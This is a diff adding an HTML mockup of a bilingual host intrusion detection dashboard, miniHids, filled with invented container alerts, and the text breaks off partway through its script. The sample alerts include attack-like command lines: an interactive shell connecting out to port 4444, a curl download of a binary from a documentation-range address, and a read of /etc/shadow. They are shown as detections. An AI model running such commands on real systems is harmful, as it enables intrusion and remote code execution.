@@ -1,0 +1,593 @@
+<!doctype html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>miniHids operations mockup</title>
+<style>
+:root {
+  --bg:#eef3f8; --panel:#fff; --sunk:#f3f7fb; --line:#cfdbe8; --ink:#0c1a2b; --ink2:#38506a; --ink3:#58718c;
+  --side:#07101d; --side-ink:#8fb0c8; --side-on:#10233a;
+  --accent:#0b7285; --accent-ink:#fff; --hover:#e6f4f8; --grid:rgba(11,114,133,.06);
+  --k-exec:#257de0; --k-connect:#00b894; --k-listen:#6a4ce2; --k-write:#ee7fac;
+  --new:#fbb315; --new-ink:#7a5000; --new-bg:#fdf0d0;
+  --crit:#dc3c3d; --crit-ink:#a82627; --crit-bg:#fbe3e3;
+  --good:#0aac23; --good-ink:#0a6b1a; --good-bg:#dff5e2;
+  --ui:"Inter","Noto Sans Arabic","Noto Sans",system-ui,sans-serif;
+  --code:"JetBrains Mono","Noto Sans Mono","DejaVu Sans Mono",ui-monospace,monospace;
+  color-scheme:light;
+}
+:root[data-theme="dark"] {
+  --bg:#050a13; --panel:#091221; --sunk:#0c1829; --line:#173451; --ink:#dcf1ff; --ink2:#a3c4da; --ink3:#6f93ae;
+  --side:#030710; --side-ink:#7fa3bd; --side-on:#0c2238;
+  --accent:#22d3ee; --accent-ink:#03131a; --hover:#0f2338; --grid:rgba(34,211,238,.045);
+  --k-exec:#338ced; --k-connect:#00a888; --k-listen:#9887ef; --k-write:#e24d8b;
+  --new:#fbb315; --new-ink:#fbc650; --new-bg:#33260a;
+  --crit:#ff4d5e; --crit-ink:#ff8d97; --crit-bg:#36101a;
+  --good:#2ee59d; --good-ink:#5ff0b5; --good-bg:#06301f;
+  color-scheme:dark;
+}
+* { box-sizing:border-box; }
+body { margin:0; background:var(--bg); color:var(--ink); font:14px/1.6 var(--ui); font-variant-numeric:tabular-nums; }
+button,input,select { font:inherit; color:inherit; }
+button { cursor:pointer; }
+:focus-visible { outline:2px solid var(--accent); outline-offset:2px; }
+code,.mono { font-family:var(--code); font-size:12.5px; direction:ltr; unicode-bidi:isolate; overflow-wrap:anywhere; }
+h1 { font-size:19px; margin:0; font-weight:700; }
+h2 { font-size:14px; margin:0; font-weight:700; }
+
+.shell { display:grid; grid-template-columns:232px minmax(0,1fr); min-height:100vh; }
+aside { background:var(--side); color:var(--side-ink); display:flex; flex-direction:column; padding:14px 10px; position:sticky; top:0; height:100vh; }
+.logo { display:flex; align-items:center; gap:9px; color:#fff; font-weight:800; font-size:17px; padding:4px 8px 18px; direction:ltr; justify-content:flex-end; }
+[dir="ltr"] .logo { justify-content:flex-start; }
+aside nav { display:flex; flex-direction:column; gap:2px; }
+aside nav button { display:flex; align-items:center; gap:10px; background:none; border:0; border-radius:6px; padding:8px 10px; text-align:start; color:inherit; }
+aside nav button:hover { background:var(--side-on); color:#fff; }
+aside nav button[aria-current="page"] { background:var(--side-on); color:#fff; font-weight:600; }
+aside nav .n { margin-inline-start:auto; background:var(--new); color:#1a1200; border-radius:99px; min-width:20px; font-size:11.5px; font-weight:700; text-align:center; }
+.host { margin-top:auto; border-top:1px solid #24324b; padding:12px 8px 0; font-size:12.5px; }
+.host b { display:block; color:#fff; font-family:var(--code); direction:ltr; }
+.pulse { display:inline-block; width:8px; height:8px; border-radius:50%; background:var(--good); margin-inline-end:6px; }
+.pulse.bad { background:var(--crit); }
+
+.top { display:flex; flex-wrap:wrap; align-items:center; gap:10px; padding:12px 22px; background:var(--panel); border-bottom:1px solid var(--line); position:sticky; top:0; z-index:5; }
+.top h1 { margin-inline-end:auto; }
+.seg { display:inline-flex; border:1px solid var(--line); border-radius:6px; overflow:hidden; }
+.seg button { border:0; background:none; padding:4px 11px; color:var(--ink2); }
+.seg button[aria-pressed="true"] { background:var(--hover); color:var(--ink); font-weight:700; }
+.btn { background:var(--panel); border:1px solid var(--line); border-radius:6px; padding:5px 12px; }
+.btn:hover { background:var(--hover); }
+.btn.primary { background:var(--accent); border-color:var(--accent); color:var(--accent-ink); font-weight:600; }
+.btn.danger { color:var(--crit-ink); border-color:var(--crit); }
+.btn:disabled { opacity:.45; cursor:default; }
+main { padding:18px 22px 60px; display:flex; flex-direction:column; gap:16px; }
+
+.panel { background:var(--panel); border:1px solid var(--line); border-radius:8px; min-width:0; }
+.panel>header { display:flex; flex-wrap:wrap; align-items:center; gap:10px; padding:11px 16px; border-bottom:1px solid var(--line); }
+.panel>header h2 { margin-inline-end:auto; }
+.sub { color:var(--ink3); font-size:12.5px; }
+
+.kpis { display:grid; grid-template-columns:repeat(4,minmax(0,1fr)); }
+.kpi { padding:14px 18px; border-inline-start:1px solid var(--line); }
+.kpi:first-child { border-inline-start:0; }
+.kpi .v { font-size:28px; font-weight:750; line-height:1.25; }
+.kpi .v small { font-size:13px; font-weight:500; color:var(--ink3); margin-inline-start:6px; }
+.kpi .l { color:var(--ink2); }
+
+.badge { display:inline-flex; align-items:center; gap:5px; border-radius:4px; padding:0 7px; font-size:12px; font-weight:600; white-space:nowrap; background:var(--sunk); color:var(--ink2); }
+.badge.new { background:var(--new-bg); color:var(--new-ink); }
+.badge.crit { background:var(--crit-bg); color:var(--crit-ink); }
+.badge.good { background:var(--good-bg); color:var(--good-ink); }
+.shape { display:inline-block; width:9px; height:9px; flex:none; }
+.shape.new { background:var(--new); border-radius:50%; }
+.shape.crit { background:var(--crit); transform:rotate(45deg); }
+
+/* timeline: one lane per container, time always runs left to right */
+.lanes { padding:6px 16px 12px; }
+.lane { display:grid; grid-template-columns:120px minmax(0,1fr); align-items:center; gap:12px; height:30px; }
+.lane .name { background:none; border:0; padding:0; text-align:start; font-family:var(--code); font-size:12.5px; white-space:nowrap; overflow:hidden; text-overflow:ellipsis; }
+.lane .name:hover { color:var(--accent); }
+.track { position:relative; height:100%; direction:ltr; }
+.track::before { content:""; position:absolute; left:0; right:0; top:50%; border-top:1px solid var(--line); }
+.track.learn::before { border-top:3px dotted var(--ink3); opacity:.45; }
+.mark { position:absolute; top:50%; width:22px; height:22px; margin:-11px 0 0 -11px; background:none; border:0; padding:0; display:grid; place-items:center; }
+.mark .shape { width:12px; height:12px; box-shadow:0 0 0 2px var(--panel); }
+.mark.closed .shape { opacity:.35; }
+.axis { display:grid; grid-template-columns:120px minmax(0,1fr); gap:12px; color:var(--ink3); font-size:11.5px; }
+.axis div:last-child { display:flex; justify-content:space-between; direction:ltr; }
+.legend { display:flex; flex-wrap:wrap; gap:14px; font-size:12.5px; color:var(--ink2); }
+.legend span { display:inline-flex; align-items:center; gap:6px; }
+.sw { width:10px; height:10px; border-radius:2px; }
+
+.two { display:grid; grid-template-columns:minmax(0,3fr) minmax(0,2fr); gap:16px; align-items:start; }
+.table-wrap { overflow-x:auto; }
+table { width:100%; border-collapse:collapse; }
+th { text-align:start; font-weight:600; color:var(--ink3); font-size:12px; padding:8px 14px; background:var(--sunk); border-bottom:1px solid var(--line); white-space:nowrap; }
+td { padding:9px 14px; border-bottom:1px solid var(--line); vertical-align:middle; }
+tbody tr:last-child td { border-bottom:0; }
+tbody tr.click { cursor:pointer; }
+tbody tr.click:hover, tbody tr.sel { background:var(--hover); }
+td.tight { white-space:nowrap; }
+.empty { padding:28px 16px; text-align:center; color:var(--ink3); }
+
+.filters { display:flex; flex-wrap:wrap; gap:8px; align-items:center; }
+.filters input[type="search"] { width:min(280px,100%); border:1px solid var(--line); border-radius:6px; background:var(--panel); padding:5px 10px; }
+.filters select { border:1px solid var(--line); border-radius:6px; background:var(--panel); padding:5px 8px; }
+
+.stack { display:flex; gap:2px; height:8px; width:150px; direction:ltr; }
+.stack i { display:block; border-radius:2px; }
+.meter { width:110px; height:6px; background:var(--line); border-radius:3px; overflow:hidden; direction:ltr; }
+.meter i { display:block; height:100%; background:var(--accent); }
+
+.scrim { position:fixed; inset:0; background:rgba(8,14,24,.4); z-index:8; }
+.drawer { position:fixed; top:0; bottom:0; inset-inline-end:0; width:min(520px,100%); background:var(--panel); border-inline-start:1px solid var(--line); z-index:9; display:flex; flex-direction:column; box-shadow:0 0 40px rgba(8,14,24,.25); }
+.drawer>header { padding:14px 18px; border-bottom:1px solid var(--line); display:flex; gap:10px; align-items:flex-start; }
+.drawer>header div { margin-inline-end:auto; }
+.drawer .body { overflow:auto; padding:16px 18px; display:flex; flex-direction:column; gap:18px; }
+.drawer footer { border-top:1px solid var(--line); padding:12px 18px; display:flex; flex-wrap:wrap; gap:8px; align-items:center; }
+.chain { display:flex; flex-direction:column; gap:0; }
+.node { border:1px solid var(--line); border-radius:6px; padding:8px 12px; background:var(--sunk); }
+.node.new { border-color:var(--new); background:var(--new-bg); }
+.node.crit { border-color:var(--crit); background:var(--crit-bg); }
+.node .sub { display:block; }
+.edge { margin-inline-start:22px; border-inline-start:2px solid var(--line); padding:4px 14px; color:var(--ink3); font-size:12.5px; }
+dl { display:grid; grid-template-columns:auto 1fr; gap:6px 18px; margin:0; }
+dt { color:var(--ink3); } dd { margin:0; }
+pre { margin:0; padding:10px 12px; background:var(--sunk); border:1px solid var(--line); border-radius:6px; direction:ltr; text-align:left; white-space:pre-wrap; overflow-wrap:anywhere; font:12.5px/1.6 var(--code); }
+
+.curve { width:100%; height:160px; display:block; }
+.curve text { fill:var(--ink3); font:11px var(--ui); }
+.tip { position:fixed; z-index:20; pointer-events:none; background:var(--ink); color:var(--panel); border-radius:6px; padding:6px 10px; font-size:12.5px; max-width:280px; }
+.toast { position:fixed; bottom:18px; inset-inline-start:250px; z-index:12; background:var(--ink); color:var(--panel); border-radius:6px; padding:8px 14px; }
+.banner { display:flex; gap:10px; align-items:center; padding:10px 16px; border-radius:8px; background:var(--crit-bg); color:var(--crit-ink); border:1px solid var(--crit); }
+.demo { font-size:12px; color:var(--ink3); border:1px dashed var(--line); border-radius:6px; padding:2px 8px; }
+.kbd { font-family:var(--code); border:1px solid var(--line); border-bottom-width:2px; border-radius:4px; padding:0 5px; font-size:11px; }
+
+@media (max-width:1100px) { .two { grid-template-columns:minmax(0,1fr); } .kpis { grid-template-columns:repeat(2,minmax(0,1fr)); } .kpi:nth-child(3) { border-inline-start:0; } .kpi:nth-child(n+3) { border-top:1px solid var(--line); } }
+@media (max-width:760px) {
+  .shell { grid-template-columns:minmax(0,1fr); }
+  aside { position:static; height:auto; flex-direction:row; align-items:center; overflow-x:auto; padding:8px; }
+  .logo { padding:0 8px; } aside nav { flex-direction:row; } aside nav button { white-space:nowrap; } .host { display:none; }
+  .top { position:static; padding:10px 12px; } main { padding:12px; }
+  .lane,.axis { grid-template-columns:84px minmax(0,1fr); }
+  .toast { inset-inline-start:12px; }
+}
+
+/* operations-room dressing: a faint survey grid, bracketed panels, figures in mono */
+body { background-image:linear-gradient(var(--grid) 1px,transparent 1px),linear-gradient(90deg,var(--grid) 1px,transparent 1px); background-size:32px 32px; }
+.panel { border-radius:2px; position:relative; }
+.panel::before,.panel::after { content:""; position:absolute; width:11px; height:11px; border:2px solid var(--accent); pointer-events:none; }
+.panel::before { top:-1px; left:-1px; border-width:2px 0 0 2px; }
+.panel::after { bottom:-1px; right:-1px; border-width:0 2px 2px 0; }
+.btn,.seg,.badge,.node,pre,.drawer .btn { border-radius:2px; }
+.kpi .v { font-family:var(--code); letter-spacing:-.02em; }
+.logo svg { color:var(--accent); }
+aside { border-inline-end:1px solid var(--line); }
+aside nav button[aria-current="page"] { box-shadow:inset 0 0 0 1px var(--line); color:var(--accent); }
+[data-theme="light"] aside nav button[aria-current="page"] { color:#5fe3f5; }
+.kpis { grid-template-columns:1.4fr repeat(3,minmax(0,1fr)); }
+.threat .v { color:var(--crit-ink); }
+.threat.mid .v { color:var(--new-ink); } .threat.low .v { color:var(--good-ink); }
+.levels { display:flex; gap:3px; margin-top:6px; direction:ltr; max-width:200px; }
+.levels i { flex:1; height:6px; background:var(--line); }
+.levels i.on { background:currentColor; }
+.threat .levels { color:var(--crit); } .threat.mid .levels { color:var(--new); } .threat.low .levels { color:var(--good); }
+
+.scope { display:grid; grid-template-columns:minmax(0,3fr) minmax(0,2fr); gap:16px; }
+.map { width:100%; height:auto; display:block; direction:ltr; }
+.map text { fill:var(--ink2); font:14px var(--code); }
+.map .dim { fill:var(--ink3); font-size:12.5px; }
+.map .node-hit { cursor:pointer; outline:none; }
+.map .node-hit:hover circle.body,.map .node-hit:focus-visible circle.body { stroke-width:3; }
+.sweep { transform-origin:400px 230px; animation:sweep 9s linear infinite; }
+.ping { animation:ping 1.8s ease-out infinite; transform-box:fill-box; transform-origin:center; }
+.flow { animation:flow .9s linear infinite; }
+@keyframes sweep { to { transform:rotate(360deg); } }
+@keyframes ping { from { transform:scale(1); opacity:.9; } to { transform:scale(2.3); opacity:0; } }
+@keyframes flow { to { stroke-dashoffset:-14; } }
+@media (prefers-reduced-motion:reduce) { .sweep,.ping,.flow { animation:none; } .sweep { display:none; } }
+
+.feed { list-style:none; margin:0; padding:6px 0; direction:ltr; text-align:left; font:12.5px/1.5 var(--code); max-height:430px; overflow:auto; }
+.feed button { display:grid; grid-template-columns:auto 44px minmax(0,1fr); gap:10px; width:100%; background:none; border:0; border-inline-start:2px solid transparent; padding:6px 14px; text-align:left; }
+.feed button:hover { background:var(--hover); border-inline-start-color:var(--accent); }
+.feed time { color:var(--ink3); }
+.feed .lvl { font-weight:700; } .feed .crit .lvl { color:var(--crit-ink); } .feed .new .lvl { color:var(--new-ink); }
+.feed .msg { overflow-wrap:anywhere; } .feed .msg span { color:var(--ink3); display:block; }
+@media (max-width:1100px) { .scope { grid-template-columns:minmax(0,1fr); } .kpis { grid-template-columns:repeat(2,minmax(0,1fr)); } }
+</style>
+</head>
+<body>
+<div id="root"></div>
+<script>
+"use strict";
+/* Invented containers, documentation address ranges. Nothing comes from a real host. */
+const C = [
+  {name:"edge-proxy", image:"traefik:3.1", id:"9f2c41ab", state:"watching", k:{exec:4,connect:9,listen:2,write:3}, learned:[3,9,12,14,15,16,17,17,18,18,18,18]},
+  {name:"shop-web", image:"nginx:1.28", id:"146adea4", state:"watching", k:{exec:14,connect:3,listen:2,write:6}, learned:[8,17,21,23,24,24,25,25,25,25,25,25]},
+  {name:"shop-api", image:"shop/api:2.4.1", id:"5ed9088a", state:"watching", k:{exec:11,connect:12,listen:1,write:5}, learned:[6,12,18,22,24,26,27,28,28,29,29,29]},
+  {name:"shop-db", image:"postgres:17", id:"a9bb60d2", state:"watching", k:{exec:19,connect:2,listen:1,write:11}, learned:[10,19,25,28,30,31,31,32,32,33,33,33]},
+  {name:"cache", image:"redis:8", id:"d3483490", state:"watching", k:{exec:3,connect:1,listen:1,write:2}, learned:[5,6,7,7,7,7,7,7,7,7,7,7]},
+  {name:"worker", image:"shop/worker:2.4.1", id:"4f096aa5", state:"review", k:{exec:22,connect:8,listen:0,write:9}, learned:[5,11,16,22,26,30,33,35,37,38,39,39]},
+  {name:"mailer", image:"shop/mailer:1.0.3", id:"1562a643", state:"learning", left:9, k:{exec:7,connect:4,listen:1,write:3}, learned:[2,5,8,10,12,13,14,15]},
+];
+const A = [
+  {id:41, t:"new", box:"shop-web", kind:"exec", h:0.07, n:1, parent:"/usr/sbin/nginx", bin:"/bin/sh", target:null, ev:"/bin/sh -c 'id; uname -a'"},
+  {id:40, t:"new", box:"shop-api", kind:"connect", h:0.4, n:12, parent:"/usr/local/bin/node", bin:"/usr/bin/sh", target:"203.0.113.0/24 :4444", ev:"/usr/bin/sh -i"},
+  {id:39, t:"crit", box:"shop-web", rule:"Terminal shell in container", h:0.1, n:2, parent:"/usr/sbin/nginx", bin:"/bin/sh", target:null, ev:"proc.cmdline=sh -i user=www-data"},
+  {id:38, t:"crit", box:"shop-db", rule:"Read sensitive file untrusted", h:1.2, n:66, parent:"runc", bin:"pg_isready", target:"/etc/shadow", ev:"pg_isready -U app -d shop"},
+  {id:37, t:"new", box:"shop-api", kind:"write", h:5.5, n:3, parent:"/usr/bin/sh", bin:"/usr/bin/curl", target:"/usr/local/bin", ev:"curl -s -o /usr/local/bin/x http://203.0.113.9/x"},
+  {id:36, t:"new", box:"edge-proxy", kind:"connect", h:9.8, n:1, parent:"<runtime>", bin:"/usr/local/bin/traefik", target:"198.51.100.0/24 :443", ev:"traefik traefik --providers.docker"},
+  {id:35, t:"new", box:"cache", kind:"exec", h:15.2, n:1, parent:"<runtime>", bin:"/usr/local/bin/redis-cli", target:null, ev:"redis-cli --scan", status:"normal"},
+  {id:34, t:"new", box:"shop-db", kind:"exec", h:21, n:4, parent:"/bin/sh", bin:"/usr/bin/pg_dump", target:null, ev:"pg_dump -U app shop --password=***", status:"normal"},
+  {id:33, t:"new", box:"shop-web", kind:"connect", h:70, n:2, parent:"/usr/sbin/nginx", bin:"/usr/sbin/nginx", target:"10.20.0.0/24 :9000", ev:"nginx: worker process", status:"normal"},
+].map(a => ({status:"open", ...a}));
+
+const T = {
+ ar:{ overview:"مركز العمليات", threat:"مستوى التهديد", lvl:["هادئ","متوسط","مرتفع"], because:(c,n)=>`${c} هجوم معروف و${n} سلوك جديد دون قرار`, map:"خريطة الخادم", mapSub:"الحاويات داخل المحيط، وما يخرج منه اتصال بالإنترنت", ext:"الإنترنت", mOk:"معتاد", feed:"سجل التنبيهات المباشر", alerts:"التنبيهات", boxes:"الحاويات", sensors:"المستشعرات", settings:"الإعدادات",
+  running:"المراقبة تعمل", partly:"المراقبة متعطلة جزئياً", range:{1:"ساعة",24:"24 ساعة",168:"7 أيام"}, demo:"بيانات وهمية", fault:"جرّب حالة العطل", unfault:"أنهِ العطل",
+  kOpen:"تنبيهات مفتوحة", kWatched:"حاويات تحت المراقبة", kRate:"معدل التنبيهات", kSensors:"مستشعرات سليمة", perH:"في الساعة", target:"الهدف أقل من 1", of:"من",
+  timeline:"ما خرج عن المعتاد", timelineSub:"سطر لكل حاوية. اضغط على العلامة لمعرفة التفاصيل.", tNew:"سلوك جديد", tCrit:"هجوم معروف", tClosed:"تمت معالجته (باهت)", tLearn:"ما زالت تتعلم", now:"الآن", ago:h=>`قبل ${h}`,
+  asTable:"عرض كجدول", asChart:"عرض كخط زمني", latest:"أحدث التنبيهات المفتوحة", all:"الكل", attention:"تحتاج قرارك", review:"أنهت التعلم وتنتظر مراجعتك", learning:"تتعلم", left:h=>`باقي ${h} ساعة`, reviewBtn:"راجع",
+  sev:"النوع", box:"الحاوية", what:"ما حدث", count:"التكرار", last:"آخر مرة", status:"الحالة", open:"مفتوح", normal:"طبيعي", dangerous:"خطر",
+  search:"ابحث في العمليات والمسارات والعناوين", allBoxes:"كل الحاويات", allTypes:"كل الأنواع", allStatus:"كل الحالات", none:"لا توجد تنبيهات تطابق التصفية.",
+  markN:"طبيعي", markD:"خطر", selected:n=>`محدد: ${n}`, keys:"للتنقل", keysN:"طبيعي", keysD:"خطر",
+  did:{exec:"شغّلت برنامجاً لأول مرة",connect:"اتصلت بعنوان جديد",write:"كتبت في مجلد جديد",listen:"فتحت منفذاً جديداً"},
+  chain:"سلسلة العمليات", parentL:"العملية الأم", binL:"البرنامج", targetL:{connect:"العنوان",write:"المجلد",listen:"المنفذ",rule:"الملف"}, started:"شغّلت", did2:{connect:"اتصلت بـ",write:"كتبت في",listen:"استمعت على",rule:"قرأت"},
+  details:"التفاصيل", source:"المصدر", srcP:"ملف السلوك", srcF:"قواعد Falco", first:"أول مرة", cmd:"سطر الأمر (الأسرار محجوبة)", usual:"المعتاد لهذه الحاوية",
+  addUsual:"طبيعي، أضفه للمعتاد", closeIt:"طبيعي، أغلقه", danger:"خطر، احتفظ به", noblock:"miniHids لا يوقف شيئاً. يسجل قرارك فقط.", saved:n=>`سُجل القرار على ${n} تنبيه`, close:"إغلاق",
+  image:"الصورة", state:"الحالة", behaviours:"السلوك المتعلم", openA:"تنبيهات", watching:"مراقَبة", reviewS:"تنتظر المراجعة", learnS:"تتعلم",
+  kind:{exec:"تشغيل",connect:"اتصال",listen:"استماع",write:"كتابة"},
+  curve:"متى استقر التعلم", curveSub:"عدد السلوكيات المعروفة مع الوقت. إن استمر الخط بالصعود فالتعلم لم يكتمل.", settled:"استقر: لم يظهر جديد منذ مدة", rising:"ما زال يزداد: يُفضَّل تمديد التعلم",
+  learnedList:"ما تعلمته الأداة", approve:"اعتمد هذه الحاوية", remove:"احذف", removed:"حُذف من المعتاد", more:n=>`و${n} أخرى`, back:"كل الحاويات",
+  sName:"المستشعر", sRole:"مهمته", sLast:"آخر بيانات", ok:"سليم", down:"متعطل", roles:["يكتشف الهجمات المعروفة","يرصد التشغيل والاتصال والكتابة","يخبر باسم الحاوية فقط","يتعلم ويقارن وينبه"],
+  counters:"عدادات الفقد", cn:["أسطر لم تُفهم","أحداث بلا اسم حاوية","إشعارات لم تُرسل"], sec:s=>`قبل ${s} ث`, faultText:"لا تصل أحداث الكتابة من Tetragon منذ 10 دقائق، فما يُكتب من ملفات غير مراقَب الآن.", toSensors:"افتح المستشعرات",
+  setL:"مدة التعلم", setLv:"72 ساعة", setN:"الإشعارات", setNv:"متوقفة", setO:"غير مراقبة (مكونات الأداة نفسها)", setHow:"تُغيَّر هذه القيم في ملف deploy/.env ثم يعاد التشغيل. اللوحة تعرضها فقط." },
+ en:{ overview:"Operations", threat:"Threat level", lvl:["Calm","Raised","High"], because:(c,n)=>`${c} known attacks and ${n} new behaviours undecided`, map:"Host map", mapSub:"Containers inside the perimeter; anything leaving it goes to the internet", ext:"internet", mOk:"Usual", feed:"Live alert log", alerts:"Alerts", boxes:"Containers", sensors:"Sensors", settings:"Settings",
+  running:"Watching", partly:"Partly blind", range:{1:"1 h",24:"24 h",168:"7 d"}, demo:"Sample data", fault:"Show a fault", unfault:"End the fault",
+  kOpen:"Open alerts", kWatched:"Containers watched", kRate:"Alert rate", kSensors:"Sensors healthy", perH:"per hour", target:"Target: under 1", of:"of",
+  timeline:"Outside the usual", timelineSub:"One lane per container. Select a mark for details.", tNew:"New behaviour", tCrit:"Known attack", tClosed:"Handled (faded)", tLearn:"Still learning", now:"now", ago:h=>`${h} ago`,
+  asTable:"Show as table", asChart:"Show as timeline", latest:"Latest open alerts", all:"All", attention:"Needs your decision", review:"Finished learning, waiting for review", learning:"Learning", left:h=>`${h} h left`, reviewBtn:"Review",
+  sev:"Type", box:"Container", what:"What happened", count:"Count", last:"Last seen", status:"Status", open:"Open", normal:"Normal", dangerous:"Dangerous",
+  search:"Search programs, paths, addresses", allBoxes:"All containers", allTypes:"All types", allStatus:"All statuses", none:"No alerts match these filters.",
+  markN:"Normal", markD:"Dangerous", selected:n=>`${n} selected`, keys:"to move", keysN:"normal", keysD:"dangerous",
+  did:{exec:"Ran a program for the first time",connect:"Connected somewhere new",write:"Wrote in a new folder",listen:"Opened a new port"},
+  chain:"Process chain", parentL:"Parent", binL:"Program", targetL:{connect:"Address",write:"Folder",listen:"Port",rule:"File"}, started:"started", did2:{connect:"connected to",write:"wrote in",listen:"listened on",rule:"read"},
+  details:"Details", source:"Source", srcP:"Behaviour profile", srcF:"Falco rules", first:"First seen", cmd:"Command line (secrets masked)", usual:"Usual for this container",
+  addUsual:"Normal, add to usual", closeIt:"Normal, close it", danger:"Dangerous, keep it", noblock:"miniHids blocks nothing. It records your decision.", saved:n=>`Recorded for ${n} alert(s)`, close:"Close",
+  image:"Image", state:"State", behaviours:"Learned behaviour", openA:"Alerts", watching:"Watching", reviewS:"Awaiting review", learnS:"Learning",
+  kind:{exec:"Runs",connect:"Connects",listen:"Listens",write:"Writes"},
+  curve:"Has learning settled?", curveSub:"Known behaviours over time. A line still climbing means it has not learned enough.", settled:"Settled: nothing new for a while", rising:"Still growing: consider learning longer",
+  learnedList:"What was learned", approve:"Approve this container", remove:"Remove", removed:"Removed from usual", more:n=>`and ${n} more`, back:"All containers",
+  sName:"Sensor", sRole:"Job", sLast:"Last data", ok:"Healthy", down:"Failing", roles:["Catches known attacks","Sees programs, connections and writes","Answers a container's name only","Learns, compares, alerts"],
+  counters:"Loss counters", cn:["Lines not understood","Events with no container name","Notifications not sent"], sec:s=>`${s} s ago`, faultText:"No write events from Tetragon for 10 minutes: file writes are not being watched.", toSensors:"Open sensors",
+  setL:"Learning period", setLv:"72 hours", setN:"Notifications", setNv:"Off", setO:"Not profiled (our own parts)", setHow:"Change these in deploy/.env and restart. This page only shows them." },
+};
+
+const SAMPLE = {
+  exec:["/usr/local/bin/node","/usr/bin/sh","/usr/bin/curl","/usr/bin/sed","/usr/bin/find","/usr/local/bin/python","/usr/bin/gzip"],
+  connect:["10.20.0.0/24 :5432","10.20.0.0/24 :6379","198.51.100.0/24 :443","10.20.0.0/24 :9000","192.0.2.0/24 :587"],
+  listen:["tcp :80","tcp :443"], write:["/var/log/app","/tmp/*","/var/cache/*","/run","/app/media"],
+};
+const S = {lang:"ar", dark:true, page:"overview", range:24, open:null, box:null, sel:new Set(), q:"", fBox:"", fType:"", fStatus:"open", table:false, fault:false, gone:new Set(), approved:new Set(), toast:""};
+let t = T.ar, toastTimer;
+
+function h(tag, props = {}, ...kids) {
+  const ns = ["svg","g","path","line","text","circle","ellipse"].includes(tag) ? "http://www.w3.org/2000/svg" : null;
+  const node = ns ? document.createElementNS(ns, tag) : document.createElement(tag);
+  for (const [k, v] of Object.entries(props)) {
+    if (k.startsWith("on")) node.addEventListener(k.slice(2), v);
+    else if (v !== false && v != null) node.setAttribute(k, v === true ? "" : v);
+  }
+  node.append(...kids.flat(Infinity).filter(x => x !== null && x !== false && x !== undefined));
+  return node;
+}
+const set = changes => { Object.assign(S, changes); render(); };
+const code = x => h("code", {}, x);
+const ago = hours => t.ago(hours < 1 ? `${Math.max(1, Math.round(hours * 60))} ${S.lang === "ar" ? "د" : "min"}` : hours < 48 ? `${Math.round(hours)} ${S.lang === "ar" ? "س" : "h"}` : `${Math.round(hours / 24)} ${S.lang === "ar" ? "يوم" : "d"}`);
+const title = a => a.rule || t.did[a.kind];
+const subject = a => a.target || a.bin;
+const stateOf = c => S.approved.has(c.name) ? "watching" : c.state;
+const openAlerts = () => A.filter(a => a.status === "open");
+const badge = a => h("span", {class:`badge ${a.t}`}, h("span", {class:`shape ${a.t}`}), a.t === "new" ? t.tNew : t.tCrit);
+const statusBadge = s => h("span", {class:"badge" + (s === "dangerous" ? " crit" : s === "normal" ? " good" : "")}, t[s]);
+const panel = (head, ...body) => h("section", {class:"panel"}, h("header", {}, ...head), ...body);
+
+function mark(ids, how) {
+  const hit = A.filter(a => ids.includes(a.id));
+  hit.forEach(a => a.status = how);
+  clearTimeout(toastTimer);
+  toastTimer = setTimeout(() => set({toast:""}), 2500);
+  set({open:null, sel:new Set(), toast:t.saved(hit.length)});
+}
+
+function tip(node, text) {
+  const show = e => {
+    document.querySelector(".tip")?.remove();
+    const box = node.getBoundingClientRect(), bubble = h("div", {class:"tip"}, text);
+    document.body.append(bubble);
+    bubble.style.top = `${box.top - bubble.offsetHeight - 6}px`;
+    bubble.style.left = `${Math.min(Math.max(8, box.left - bubble.offsetWidth / 2), innerWidth - bubble.offsetWidth - 8)}px`;
+  };
+  const hide = () => document.querySelector(".tip")?.remove();
+  node.addEventListener("pointerenter", show); node.addEventListener("focus", show);
+  node.addEventListener("pointerleave", hide); node.addEventListener("blur", hide);
+  return node;
+}
+
+function alertTable(list, {select = false} = {}) {
+  if (!list.length) return h("div", {class:"empty"}, t.none);
+  return h("div", {class:"table-wrap"}, h("table", {},
+    h("thead", {}, h("tr", {}, select ? h("th", {}) : null, ...[t.sev, t.box, t.what, t.count, t.last, t.status].map(x => h("th", {}, x)))),
+    h("tbody", {}, list.map(a => h("tr", {class:"click" + (S.open === a.id ? " sel" : ""), tabindex:0, onclick:() => set({open:a.id}),
+        onkeydown:e => { if (e.key === "Enter") set({open:a.id}); }},
+      select ? h("td", {class:"tight", onclick:e => e.stopPropagation()}, h("input", {type:"checkbox", "aria-label":`#${a.id}`, checked:S.sel.has(a.id),
+        onchange:e => { const sel = new Set(S.sel); e.target.checked ? sel.add(a.id) : sel.delete(a.id); set({sel}); }})) : null,
+      h("td", {class:"tight"}, badge(a)),
+      h("td", {class:"tight"}, code(a.box)),
+      h("td", {}, h("div", {}, a.rule ? h("bdi", {}, a.rule) : title(a)), h("div", {class:"sub"}, code(subject(a)))),
+      h("td", {class:"tight"}, `×${a.n}`),
+      h("td", {class:"tight"}, ago(a.h)),
+      h("td", {class:"tight"}, statusBadge(a.status)))))));
+}
+
+// Only public destinations are drawn: a private /24 does not say which container answered.
+const OUTSIDE = [
+  {from:"edge-proxy", to:"198.51.100.0/24 :443", x:735, y:92},
+  {from:"shop-api", to:"192.0.2.0/24 :587", x:735, y:372},
+  {from:"shop-api", to:"203.0.113.0/24 :4444", x:735, y:232, alert:40},
+];
+
+function hostMap() {
+  const cx = 400, cy = 230, open = openAlerts();
+  const at = Object.fromEntries(C.map((c, i) => { const a = -Math.PI / 2 + i * 2 * Math.PI / C.length; return [c.name, [cx + 205 * Math.cos(a), cy + 150 * Math.sin(a)]]; }));
+  const g = (props, ...kids) => h("g", props, ...kids);
+  const links = OUTSIDE.map(o => {
+    const bad = o.alert && open.some(a => a.id === o.alert), [x, y] = at[o.from];
+    const color = bad ? "var(--crit)" : "var(--accent)";
+    return g({}, h("path", {d:`M${x},${y} Q${(x + o.x) / 2 + 40},${(y + o.y) / 2 - 26} ${o.x},${o.y}`, fill:"none", stroke:color,
+        "stroke-width":bad ? 2.2 : 1, "stroke-dasharray":bad ? "8 6" : "2 4", class:bad ? "flow" : "", opacity:bad ? 1 : .65}),
+      h("circle", {cx:o.x, cy:o.y, r:5, fill:color}),
+      h("text", {x:o.x, y:o.y + 20, "text-anchor":"middle", class:bad ? "" : "dim", style:bad ? "fill:var(--crit-ink)" : ""}, o.to));
+  });
